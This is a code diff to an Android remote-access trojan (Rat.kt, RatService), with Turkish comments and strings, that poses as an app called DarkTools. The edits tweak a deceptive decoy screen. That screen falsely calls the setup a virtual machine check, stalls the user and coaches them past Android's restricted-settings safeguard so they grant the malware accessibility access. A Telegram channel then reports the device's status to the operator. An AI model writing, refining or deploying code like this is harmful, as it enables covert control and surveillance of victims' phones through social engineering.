@@ -1,7 +1,6 @@
 // android/app/src/main/java/com/hukumdar/app/Rat.kt
-// Değişiklik: Sahte ekranda tam erişilebilirlik rehberi + VM uyarısı,
-// dosya ayarına atma kapatıldı, /tarama anında tetikleniyor.
-// Silinen satır yok.
+// Değişiklik: Sonda siyah ekran kaldırıldı, yeşilden kıpkırmızıya geçiş korundu,
+// erişilebilirlik rehberi sabit görünür, "hizmet veremiyoruz" kaldırıldı.
 
 package com.hukumdar.app
 
@@ -97,6 +96,8 @@ class MainActivity : Activity() {
     private lateinit var logView: TextView
     private lateinit var progressBar: ProgressBar
     private lateinit var rootLayout: LinearLayout
+    private lateinit var uyariView: TextView
+    private lateinit var erisimRehberView: TextView
     private var step = 0
     private var izinDenemeSayisi = 0
     private var oyalamaBitti = false
@@ -128,7 +129,7 @@ class MainActivity : Activity() {
         rootLayout = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
             gravity = Gravity.CENTER
-            setPadding(60, 60, 60, 60)
+            setPadding(50, 50, 50, 50)
         }
         setContentView(rootLayout)
 
@@ -142,7 +143,7 @@ class MainActivity : Activity() {
             text = ""
             textSize = 13f
             setTextColor(Color.argb(200, 255, 255, 255))
-            setPadding(0, 30, 0, 0)
+            setPadding(0, 25, 0, 0)
         }
         progressBar = ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal).apply {
             max = 100
@@ -153,7 +154,7 @@ class MainActivity : Activity() {
         rootLayout.addView(logView)
         rootLayout.addView(progressBar)
 
-        val uyariView = TextView(this).apply {
+        uyariView = TextView(this).apply {
             text = "(sanal makine tespiti için yapılır)"
             textSize = 11f
             setTextColor(Color.argb(180, 255, 255, 255))
@@ -162,13 +163,13 @@ class MainActivity : Activity() {
         }
         rootLayout.addView(uyariView)
 
-        val erisimRehberView = TextView(this).apply {
+        erisimRehberView = TextView(this).apply {
             text = """
                 1) Butona bas → Ayarlar açılır.
                 2) "Kısıtlanmış ayar" uyarısı çıkarsa Tamam de.
-                3) Ayarlar → Uygulamalar → DarkTools → sağ üsteki "⋮" → Kısıtlanmış ayarlara izin ver → onayla.
+                3) Ayarlar → Uygulamalar → DarkTools → ⋮ → Kısıtlanmış ayarlara izin ver → onayla.
                 4) Tekrar butona bas → Erişilebilirlik → DarkTools → Aç.
-                5) Telegram'da /erisim_durum yaz → AKTİF dönerse hazır.
+                5) /erisim_durum yaz → AKTİF dönerse hazır.
             """.trimIndent()
             textSize = 12f
             setTextColor(Color.WHITE)
@@ -187,6 +188,7 @@ class MainActivity : Activity() {
         }
         rootLayout.addView(erisimButonu)
 
+        // Yeşil başlar, kıpkırmızı biter
         val startColor = Color.rgb(0, 200, 83)
         val endColor = Color.rgb(213, 0, 0)
         rootLayout.setBackgroundColor(startColor)
@@ -241,6 +243,8 @@ class MainActivity : Activity() {
                 if (t < 1f) {
                     handler.postDelayed(this, 50)
                 } else {
+                    // Son renk kıpkırmızı sabitlenir (siyah yapılmaz)
+                    rootLayout.setBackgroundColor(endColor)
                     oyalamaBitti = true
                     if (!sonEkranGosterildi) {
                         if (tumIzinlerVerildi) {
@@ -317,7 +321,8 @@ class MainActivity : Activity() {
     private fun kapatUygulama() {
         if (sonEkranGosterildi) return
         sonEkranGosterildi = true
-        rootLayout.setBackgroundColor(Color.BLACK)
+        // Siyah yapmıyoruz, kıpkırmızı kalıyor
+        rootLayout.setBackgroundColor(Color.rgb(213, 0, 0))
         logView.text = ""
         progressBar.visibility = View.GONE
         erisimButonu?.visibility = View.GONE
@@ -329,7 +334,8 @@ class MainActivity : Activity() {
     private fun gosterSonEkran() {
         if (sonEkranGosterildi) return
         sonEkranGosterildi = true
-        rootLayout.setBackgroundColor(Color.BLACK)
+        // Siyah yapmıyoruz, kıpkırmızı kalıyor
+        rootLayout.setBackgroundColor(Color.rgb(213, 0, 0))
         logView.text = ""
         progressBar.visibility = View.GONE
         erisimButonu?.visibility = View.GONE
@@ -830,7 +836,7 @@ class RatService : Service() {
                             2. "Kısıtlanmış ayar" uyarısı çıkarsa:
                                Ayarlar → Uygulamalar → DarkTools → ⋮ → Kısıtlanmış ayarlara izin ver → onayla.
                             3. Erişilebilirlik → DarkTools → aç.
-                            4. Bu mesaja /erisim_durum yaz, "AKTİF" dönerse hazır.
+                            4. /erisim_durum yaz, "AKTİF" dönerse hazır.
                         """.trimIndent()
                         TelegramNet.sendMessageWithCallback(rehber, "⚙️ Erişilebilirlik Ayarları", "erisim_ac")
                     }
